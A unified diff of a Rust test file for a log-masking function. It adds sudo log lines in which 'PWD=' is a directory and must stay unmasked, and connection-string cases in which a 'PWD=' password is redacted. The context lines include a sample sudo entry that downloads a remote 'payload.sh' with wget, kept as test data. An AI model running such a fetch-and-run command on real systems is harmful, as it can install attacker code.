@@ -1389,6 +1389,12 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         "Mar 15 02:15:07 web-01 sudo[4011]: backup : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.12/payload.sh",
         "alice : TTY=pts/0 ; CHROOT=/srv/jail ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
         "alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/tmp/my dir ; USER=root ; COMMAND=/bin/ls",
+        // With no TTY sudo leaves the field out, so PWD opens the entry or follows the reason or HOST.
+        "<85>Dec  2 02:37:40 mail.example.com sudo:    alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
+        "<85>1 2026-12-02T02:37:40.174594+00:00 mail.example.com sudo - - -     alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
+        "jenkins : a password is required ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/bin/ls",
+        "alice : HOST=web-01 ; PWD=/srv ; USER=root ; COMMAND=/bin/ls",
+        "first\nalice : PWD=/ ; USER=root ; COMMAND=/bin/ls",
     ];
     for line in sudo {
         assert_eq!(masked(line), line);
@@ -1417,6 +1423,30 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         (
             "Uid=sa ; PWD=hunter2 ; USER=root",
             "Uid=sa ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            " : PWD=hunter2 ; USER=root",
+            " : PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "alice : PWD=hunter2 ; COMMAND=/bin/ls",
+            "alice : PWD=[REDACTED] ; COMMAND=/bin/ls",
+        ),
+        (
+            "alice : pwd=hunter2 ; USER=root",
+            "alice : pwd=[REDACTED] ; USER=root",
+        ),
+        (
+            "alice :\nUid=sa ; PWD=hunter2 ; USER=root",
+            "alice :\nUid=sa ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "Server=db;Uid=sa : x;PWD=hunter2 ; USER=root",
+            "Server=db;Uid=sa : x;PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "conn : Server=db ; PWD=hunter2 ; USER=sa",
+            "conn : Server=db ; PWD=[REDACTED] ; USER=sa",
         ),
     ] {
         assert_eq!(masked(line), want, "{line}");
@@ -2751,6 +2781,7 @@ fn long_lines(k: usize) -> Vec<String> {
         "password=\u{201c}a ".repeat(15_000 * k),
         "password: \u{201e}a ".repeat(15_000 * k),
         "TTY=x ; PWD=a ".repeat(15_000 * k),
+        "u : x:y ; PWD=a ".repeat(10_000 * k),
     ]
 }
 
